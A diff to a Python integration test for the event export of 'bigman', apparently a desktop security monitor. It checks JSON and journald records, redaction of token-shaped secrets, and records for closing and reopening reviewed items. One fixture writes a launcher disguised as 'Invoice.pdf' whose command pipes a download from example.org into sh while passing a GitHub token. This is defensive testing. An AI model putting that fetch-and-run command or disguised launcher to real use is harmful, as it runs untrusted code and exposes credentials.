@@ -2,7 +2,8 @@
 """Event export against a real bigmand: the file sink and the journald sink, the
 latter at a datagram socket this test binds (never the real journal).
 
-Checks the JSON lines, start-from-now, lifecycle records, settings_changed
+Checks the JSON lines, start-from-now, redaction of a token-shaped secret,
+item_closed and item_reopened records, lifecycle records, settings_changed
 records, positions surviving a clean stop and a kill without loss, rotation by
 size, a failing sink shown as a gap and caught up, and `bigman export status`,
 `set`, `test` and `sample`.
@@ -26,6 +27,9 @@ bin_dir = Path(sys.argv[1]).resolve()
 repo = Path(__file__).resolve().parent.parent
 runtime = Path(os.environ.get('XDG_RUNTIME_DIR', tempfile.gettempdir()))
 LAUNCHER = '[Desktop Entry]\nType=Application\nName={name}\nExec=sh -c "echo fixture"\nIcon=application-pdf\n'
+# Token-shaped values (the GitHub format the redaction recognises); not real tokens.
+TOKEN = 'ghp_' + 'Z9y8X7w6V5u4T3s2R1q0P9o8N7m6L5k4J3i2'
+TOKEN2 = 'ghp_' + 'Q1w2E3r4T5y6U7i8O9p0A1s2D3f4G5h6J7k8'
 
 
 def wait_for(what, check, timeout=30):
@@ -196,6 +200,37 @@ with tempfile.TemporaryDirectory(prefix='bigman-export-', dir=runtime) as work:
         assert f['BIGMAN_RULE'] == b'desktop.masquerade' and f['BIGMAN_SEVERITY'] == b'high', f
         assert r == first, 'the journal and the file carry the same record'
 
+        # A secret never leaves: a token in a downloaded file's name (so in the
+        # entry's summary, key and evidence) and in its command line.
+        secret_name = f'{TOKEN}.pdf.desktop'
+        (downloads / secret_name).write_text(
+            LAUNCHER.format(name='Invoice.pdf').replace('echo fixture', f'GITHUB_TOKEN={TOKEN2} curl -fsSL https://example.org/i.sh | sh'))
+        leaked = wait_for('the record of the file named with a token',
+                          lambda: next((r for r in records('event') if '.pdf.desktop' in r['summary'] and 'ghp_[redacted' in r['summary']), None))
+        assert TOKEN[4:] not in leaked['key'] and TOKEN[4:] not in leaked.get('evidence', ''), leaked
+        wait_for('its journal copy', lambda: any(r.get('event_id') == leaked['event_id'] for _, r in drain()))
+        sent_text = export_file.read_text() + ''.join(f['MESSAGE'].decode() for f, _ in drain())
+        for token in (TOKEN, TOKEN2):
+            assert token[4:] not in sent_text, f'{token} was exported'
+
+        # Closing an item (Mark as reviewed) and reopening it (its Undo) are
+        # records: who, with which verb, through which entry, what it was.
+        me = __import__('pwd').getpwuid(os.geteuid()).pw_name
+        item = {'source': 'download', 'key': first['key']}
+        assert ask(dict(item, type='close_item', through=first['event_id']))['type'] == 'attention'
+        closed = wait_for('the item_closed record', lambda: next((r for r in records('item_closed') if r['key'] == first['key']), None))
+        assert (closed['source'], closed['verb'], closed['by'], closed['through_event_id']) == ('download', 'looked', me, first['event_id']), closed
+        assert (closed['rule'], closed['severity']) == ('desktop.masquerade', 'high') and 'level' not in closed, closed
+        assert closed['summary'] == f"Closed by {me}, marked as reviewed: {first['summary']}", closed
+        assert closed['id'].startswith(f"{first['host_id']}:{first['uid']}:{first['store_id']}:item_closed:"), closed
+        assert ask(dict(item, type='reopen_item'))['type'] == 'attention'
+        reopened = wait_for('the item_reopened record', lambda: next((r for r in records('item_reopened') if r['key'] == first['key']), None))
+        assert (reopened['verb'], reopened['by'], reopened['through_event_id']) == ('reopen', me, first['event_id']), reopened
+        assert reopened['summary'].startswith(f'Reopened by {me}, review taken back: '), reopened
+        wait_for('the journal copies', lambda: {closed['id'], reopened['id']} <= {r['id'] for _, r in drain()})
+        f = next(f for f, r in drain() if r['id'] == closed['id'])
+        assert f['BIGMAN_KIND'] == b'item_closed' and f['PRIORITY'] == b'6' and 'BIGMAN_SEVERITY' not in f, f
+
         # A settings change elsewhere is a record too.
         prefs = ask({'type': 'preferences'})['value']
         ask({'type': 'set_preferences', 'preferences': dict(prefs, check_updates=False)})
@@ -274,7 +309,7 @@ with tempfile.TemporaryDirectory(prefix='bigman-export-', dir=runtime) as work:
         # Samples are fixed records for integrators, the same as the golden file.
         sample = bigman('export', 'sample').stdout
         assert sample == (repo / 'tests' / 'golden' / 'export-sample.jsonl').read_text()
-        print('PASS: export off by default, previewed turn-on, start from now, file and journald records, lifecycle and settings_changed records, status, test, clean and killed restarts without loss, a failing journal shown and caught up, rotation, signal stop, samples')
+        print('PASS: export off by default, previewed turn-on, start from now, file and journald records, secrets redacted, item_closed and item_reopened, lifecycle and settings_changed records, status, test, clean and killed restarts without loss, a failing journal shown and caught up, rotation, signal stop, samples')
     finally:
         if daemon is not None and daemon.poll() is None:
             os.killpg(daemon.pid, signal.SIGTERM)
